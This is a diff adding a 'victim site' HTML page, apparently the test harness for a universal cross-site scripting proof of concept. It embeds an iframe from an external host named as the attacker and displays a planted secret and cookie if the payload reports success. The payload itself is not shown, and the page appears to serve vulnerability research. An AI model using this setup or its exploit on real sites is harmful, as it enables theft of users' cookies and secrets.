@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>victim site</title>
+<style>body{font-family:sans-serif;margin:12px;background:#e8f0fe}
+#ifr{width:100%;height:140px;border:2px dashed #666;background:#ffc}
+#banner{display:none;position:fixed;top:0;left:0;right:0;background:#0a0;color:#fff;
+  font-size:15px;padding:10px;z-index:2147483647;white-space:pre-wrap}
+h3{margin:6px 0}</style></head>
+<body>
+<h3>VICTIM SITE — <span id="org"></span></h3>
+<p>This page embeds a third-party iframe (yellow box below). If the PoC works,
+the green banner appears at the top of <b>this</b> page — attacker JavaScript
+executing in the victim origin.</p>
+<div id="ifrwrap">
+<iframe id="ifr" src="https://iamnotdisuruhsolat.github.io/heloo/attacker-iframe.html"></iframe>
+</div>
+<pre id="verdict" style="background:#000;color:#9f9;padding:8px;font-size:12px">waiting for iframe payload...</pre>
+<div id="banner"></div>
+<script>
+(function(){
+  document.getElementById('org').textContent = location.origin;
+  // main-frame-only secrets: the cross-origin iframe can NEVER read these via SOP
+  window.VICTIM_SECRET = 'mainframe-secret-' + Math.random().toString(36).slice(2);
+  document.cookie = 'victim_cookie=TOPSECRET-' + Math.random().toString(36).slice(2,8) + ';path=/';
+
+  window.addEventListener('message', function(ev){
+    var d = ev.data || {};
+    if (d.__uxssVerdict) {
+      document.getElementById('verdict').textContent =
+        'VERDICT from payload:\n' + JSON.stringify(d, null, 1);
+      var b = document.getElementById('banner');
+      b.style.display = 'block';
+      b.textContent = 'UXSS CONFIRMED — payload executed in ' + location.origin +
+        '\nsecret=' + d.secret + ' cookie=' + d.cookie;
+      document.title = 'UXSS-' + location.origin;
+    }
+  });
+
+  // control: show that the iframe itself is sandboxed by SOP (no direct access)
+  window.addEventListener('load', function(){
+    setTimeout(function(){
+      try {
+        var ifr = document.getElementById('ifr');
+        var t = ifr.contentDocument && ifr.contentDocument.title;
+        document.getElementById('verdict').textContent +=
+          '\n(control) direct iframe DOM access threw/blocked? title=' + t;
+      } catch(e) {
+        document.getElementById('verdict').textContent +=
+          '\n(control) direct iframe DOM access BLOCKED: ' + e.name +
+          ' — SOP intact; the bridge path below is the actual bypass.';
+      }
+    }, 1500);
+  });
+})();
+</script>
+</body></html>
